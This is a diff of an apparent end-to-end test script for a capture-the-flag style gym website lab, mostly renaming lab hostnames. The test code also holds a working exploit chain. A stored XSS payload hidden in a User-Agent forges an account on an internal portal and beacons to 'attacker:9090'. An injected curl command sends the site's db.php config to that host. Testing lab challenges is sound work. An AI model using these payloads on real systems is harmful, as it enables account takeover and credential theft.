@@ -130,7 +130,7 @@ def submit_review(user_agent, message):
         "/blog-single.php",
         data,
         {
-            "Host": "gym.trytopwn.test",
+            "Host": "gym.ttp",
             "User-Agent": user_agent,
             "Content-Type": "application/x-www-form-urlencoded",
         },
@@ -245,7 +245,7 @@ def main():
         ("/contact.php", b"Send a message"),
         ("/jointheclub.php", b"Get club updates"),
     ):
-        _, page = send(path, headers={"Host": "gym.trytopwn.test"})
+        _, page = send(path, headers={"Host": "gym.ttp"})
         assert marker in page, "Business route did not render: " + path
 
     contact_data = urllib.parse.urlencode({
@@ -255,14 +255,14 @@ def main():
         "message": "Please send the current induction times.",
     }).encode()
     _, contact_body = send("/contact.php", contact_data, {
-        "Host": "gym.trytopwn.test",
+        "Host": "gym.ttp",
         "Content-Type": "application/x-www-form-urlencoded",
     })
     assert b"message has been saved" in contact_body
 
     join_data = urllib.parse.urlencode({"email": "join-e2e@example.test"}).encode()
     _, join_body = send("/jointheclub.php", join_data, {
-        "Host": "gym.trytopwn.test",
+        "Host": "gym.ttp",
         "Content-Type": "application/x-www-form-urlencoded",
     })
     assert b"You are on the club update list" in join_body
@@ -274,15 +274,15 @@ def main():
         "message": "A useful note about the Saturday session.",
     }).encode()
     _, comment_body = send("/blog-single.php", normal_comment, {
-        "Host": "gym.trytopwn.test",
+        "Host": "gym.ttp",
         "User-Agent": "IronPulse-E2E-Normal",
         "Content-Type": "application/x-www-form-urlencoded",
     })
     assert b"comment has been added" in comment_body
-    _, article_after_comment = send("/blog-single.php", headers={"Host": "gym.trytopwn.test"})
+    _, article_after_comment = send("/blog-single.php", headers={"Host": "gym.ttp"})
     assert b"A useful note about the Saturday session." in article_after_comment
 
-    for internal_host in ("ftp.trytopwn.test", "development-test.trytopwn.test"):
+    for internal_host in ("ftp.ttp", "dev.ironpulse.ttp"):
         try:
             send("/", headers={"Host": internal_host})
             raise AssertionError("An internal virtual host was reachable directly: " + internal_host)
@@ -294,14 +294,14 @@ def main():
         "IronPulseReview <script>"
         "fetch('http://attacker:9090/portal-started',{mode:'no-cors'});"
         "let stage='portal-get';"
-        "fetch('http://ftp.trytopwn.test/accounts/create',{credentials:'include'})"
+        "fetch('http://ftp.ttp/accounts/create',{credentials:'include'})"
         ".then(r=>{fetch('http://attacker:9090/portal-get?status='+r.status,{mode:'no-cors'});"
         "return r.text();}).then(t=>{"
         "const d=new DOMParser().parseFromString(t,'text/html');"
         "const token=d.querySelector('input[name=_token]').value;"
         "const b=new URLSearchParams({username:'ttp-review',pass:'ReviewAccess-2026!',_token:token});"
         "stage='portal-post';"
-        "return fetch('http://ftp.trytopwn.test/accounts/store.php',{method:'POST',credentials:'include',"
+        "return fetch('http://ftp.ttp/accounts/store.php',{method:'POST',credentials:'include',"
         "headers:{'Content-Type':'application/x-www-form-urlencoded'},body:b.toString(),redirect:'manual'})"
         ".then(r=>{fetch('http://attacker:9090/portal-post?status='+r.status+'&type='+r.type,{mode:'no-cors'});"
         "if(r.type!=='opaqueredirect'&&!r.ok)throw new Error('account create HTTP '+r.status);return r;});"
@@ -349,7 +349,7 @@ def main():
         "curl -fsS --data-binary @/var/www/gym/db.php http://attacker:9090/dbconfig"
     )
     js = (
-        "<script>fetch('http://development-test.trytopwn.test/review.php?cmd='"
+        "<script>fetch('http://dev.ironpulse.ttp/review.php?cmd='"
         "+encodeURIComponent(" + json.dumps(command) + "),{mode:'no-cors'}).catch(()=>{});</script>"
     )
     submit_review("IronPulseReview " + js, "<script>please review this request</script>")
